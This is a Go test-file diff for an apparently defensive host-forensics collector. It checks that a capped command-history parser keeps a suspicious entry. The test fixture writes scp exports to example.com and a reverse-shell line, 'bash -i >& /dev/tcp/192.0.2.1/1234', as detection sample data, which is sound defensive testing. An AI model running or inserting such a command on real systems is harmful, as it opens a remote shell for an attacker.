@@ -4,12 +4,29 @@ import (
 	"fmt"
 	"os"
 	"path/filepath"
+	"strings"
 	"testing"
 	"time"
 
 	"guardian/collector/shared"
 	"guardian/model"
 )
+
+func TestTrafficHistoryQuotaPreservesSuspiciousCommands(t *testing.T) {
+	var history strings.Builder
+	for i := range cmdHistMaxItems + 1 {
+		fmt.Fprintf(&history, "scp /tmp/export-%d.zip backup@example.com:/archives/\n", i)
+	}
+	history.WriteString("bash -i >& /dev/tcp/192.0.2.1/1234 0>&1\n")
+	path := filepath.Join(t.TempDir(), ".bash_history")
+	if err := os.WriteFile(path, []byte(history.String()), 0600); err != nil {
+		t.Fatal(err)
+	}
+	got := CollectCmdHistoryFrom([]string{path})
+	if len(got) != trafficHistoryMaxItems+1 || !strings.Contains(got[0].Command, "bash -i") {
+		t.Fatalf("got %d items; missing suspicious command or incorrect traffic cap", len(got))
+	}
+}
 
 func TestTimelineCapRetainsStagingEvidenceWithoutDisplacingHighRisk(t *testing.T) {
 	head := make([]model.FileTimelineItem, TimelineMaxItems)
